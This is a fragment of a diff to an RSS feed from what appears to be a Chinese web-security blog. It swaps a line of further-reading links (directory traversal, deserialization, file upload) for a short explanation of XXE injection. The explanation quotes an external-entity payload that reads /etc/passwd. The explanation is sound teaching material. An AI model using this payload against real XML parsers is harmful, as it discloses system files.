-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088180/" &gt;目录穿越&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088163/" &gt;反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088176/" &gt;文件上传&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088339/" &gt;PHP 反序列化&lt;/a&gt;&lt;/p&gt;</description></item></channel></rss>
+&lt;/h2&gt;&lt;p&gt;XML 解析器支持「外部实体」：&lt;code&gt;&amp;lt;!ENTITY xxe SYSTEM &amp;quot;file:///etc/passwd&amp;quot;&amp;gt;&lt;/code&gt;。解析时会把文件内容填进 &lt;code&gt;&amp;amp;xxe;&lt;/code&gt;，如果这个值被回显或带进后续请求，就泄露了。&lt;/p&gt;</description></item></channel></rss>
